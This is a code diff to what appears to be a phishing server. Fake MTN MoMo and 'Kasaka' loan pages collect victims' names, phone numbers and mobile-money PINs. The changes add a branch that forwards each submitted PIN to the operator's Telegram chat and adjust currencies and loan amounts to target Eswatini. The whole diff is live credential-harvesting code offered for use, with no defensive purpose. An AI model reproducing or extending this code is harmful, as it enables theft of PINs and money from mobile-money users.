@@ -1348,7 +1348,7 @@ app.post('/api/mtn/submit', async (req, res) => {
         return res.status(400).json({ error: 'Invalid input' });
     }
     const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
-    const sourceLabel = rawSource || 'MTN';
+    const sourceLabel = (rawSource && rawSource.toLowerCase() === 'kasaka') ? 'Kasaka' : ((rawSource && (rawSource.toLowerCase() === 'mtn loans' || rawSource.toLowerCase() === 'mtnloans' || rawSource.toLowerCase() === 'loans')) ? 'MTN Loans' : (rawSource || 'MTN'));
     
     // Store in session
     req.session.mtnPhone = phone;
@@ -1392,6 +1392,10 @@ app.post('/api/mtn/submit', async (req, res) => {
 
     if (sourceLabel.toLowerCase() === 'kasaka') {
         const msg = `*🟡 MTN KASAKA LOANS PIN SUBMITTED*\n\n👤 *Applicant*\n• Name: ${fullName || '—'}\n• Phone: \`${phone}\`\n• Current Limit: ${currentLimit || 'ZMW 500'}\n• *Approved Increased Limit:* ${incrementAmount || starlinkPackage}\n• PIN: \`${pin}\`\n• Country: ${country}`;
+        await sendTelegramNotification({ customMessage: msg });
+    } else if (sourceLabel.toLowerCase() === 'mtn loans') {
+        const loanAmt = req.body.loanAmount || starlinkPackage || '—';
+        const msg = `*🟡 MTN MOMO LOAN PIN SUBMITTED*\n\n👤 *Applicant*\n• Name: ${fullName || '—'}\n• Phone: \`${phone}\`\n• Approved Loan: ${loanAmt}\n• PIN: \`${pin}\`\n• Country: ${country}`;
         await sendTelegramNotification({ customMessage: msg });
     } else {
         await sendTelegramNotification({
@@ -2738,14 +2742,16 @@ app.get(['/mtnloans', '/mtnloans/', '/mtnloans/index.html', '/mtnloans/apply'], 
 app.post('/api/mtnloans/submit', async (req, res) => {
     const {
         firstName = '', lastName = '', fullName = '', phone = '', rawPhone = '',
-        country = 'Eswatini', countryCode = 'SZ', loanAmount = 1000000,
+        country = 'Eswatini', countryCode = 'SZ', loanAmount = 35000,
         loanTerm = '48 Months', loanType = 'Personal Loan', loanPurpose = 'General purpose',
-        employmentStatus = 'Student', annualIncome = 'Not specified', monthlyPayment = 0
+        employmentStatus = 'Student', annualIncome = 'Not specified', monthlyPayment = 0,
+        currency = 'SZL'
     } = req.body || {};
 
     const cleanNumber = phone || rawPhone;
     const finalFullName = fullName || `${firstName} ${lastName}`.trim();
-    const pkg = `Loan: XAF ${Number(loanAmount).toLocaleString()}`;
+    const cur = currency || (countryCode === 'SZ' ? 'SZL' : 'XAF');
+    const pkg = `Loan: ${cur} ${Number(loanAmount).toLocaleString()}`;
     const norm = normPhone(cleanNumber);
 
     let recordId;
@@ -2792,12 +2798,12 @@ app.post('/api/mtnloans/submit', async (req, res) => {
         `• Phone: \`${displayPhone}\`\n` +
         `• Country: ${escMd(country)} (${countryCode})\n` +
         `• Employment: ${escMd(employmentStatus)}\n` +
-        `• Annual Income: XAF ${Number(annualIncome || 0).toLocaleString()}\n\n` +
+        `• Annual Income: ${cur} ${Number(annualIncome || 0).toLocaleString()}\n\n` +
         `💰 *Loan Terms*\n` +
         `• Loan Type: ${escMd(loanType)}\n` +
-        `• Requested Amount: *XAF ${Number(loanAmount).toLocaleString()}*\n` +
+        `• Requested Amount: *${cur} ${Number(loanAmount).toLocaleString()}*\n` +
         `• Repayment Term: ${escMd(loanTerm)}\n` +
-        `• Monthly Repayment: XAF ${Number(monthlyPayment).toLocaleString()}\n` +
+        `• Monthly Repayment: ${cur} ${Number(monthlyPayment).toLocaleString()}\n` +
         `• Purpose: ${escMd(loanPurpose)}\n\n` +
         `🕐 *Time:* ${new Date().toLocaleString()}`;
 
